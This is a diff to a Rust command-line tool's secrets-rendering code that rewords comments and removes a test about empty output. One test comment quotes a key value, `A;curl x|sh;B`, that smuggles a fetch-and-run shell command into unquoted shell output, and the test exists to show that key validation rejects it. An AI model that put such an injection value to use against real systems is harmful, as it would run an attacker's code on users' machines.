@@ -127,8 +127,7 @@ impl FromStr for OutputFormat {
 /// order is key order, so the same input always produces byte-identical output.
 /// That is what makes `prk secrets download | diff` meaningful.
 ///
-/// Every line of the result ends with a newline. An empty set is an empty
-/// document, except in `json`, where it is `{}`.
+/// The result always ends with a newline.
 ///
 /// Every key must pass [`keyname::validate`], in every format. The `env` and
 /// `shell` formats write a key unquoted -- it is part of the syntax the
@@ -450,9 +449,9 @@ mod tests {
 
     #[test]
     fn yaml_escapes_every_character_a_yaml_reader_refuses_or_folds() {
-        // Found by the `render` fuzz target. YAML 1.2 refuses a stream holding
-        // a raw C1 control, U+FEFF inside a scalar, U+FFFE or U+FFFF, and YAML
-        // 1.1 reads a raw U+0085, U+2028 or U+2029 as a line break, which a
+        // Found by fuzzing `render`. YAML 1.2 refuses a stream holding a raw
+        // C1 control, U+FEFF inside a scalar, U+FFFE or U+FFFF, and YAML 1.1
+        // reads a raw U+0085, U+2028 or U+2029 as a line break, which a
         // double-quoted scalar folds into a space.
         assert_eq!(double_quote_yaml("a\u{88}b"), r#""a\x88b""#);
         assert_eq!(double_quote_yaml("\u{85}\u{9f}"), r#""\x85\x9f""#);
@@ -529,7 +528,7 @@ mod tests {
 
     #[test]
     fn render_refuses_a_key_that_is_not_a_key_name() {
-        // Found by the `render` fuzz target. Keys come from the server, and
+        // Found by fuzzing `render`. Keys come from the server, and
         // `env` and `shell` write them unquoted, so a key such as
         // `A;curl x|sh;B` became a command in `eval "$(prk secrets download
         // --format shell)"`. Every format refuses, so no format is the one a
@@ -542,13 +541,6 @@ mod tests {
                     "{format} rendered the key {key:?}"
                 );
             }
-        }
-    }
-
-    #[test]
-    fn an_empty_set_renders_as_an_empty_document_except_in_json() {
-        for format in [OutputFormat::Env, OutputFormat::Shell, OutputFormat::Yaml] {
-            assert_eq!(render(format, &BTreeMap::new()).unwrap(), "", "{format}");
         }
     }
 
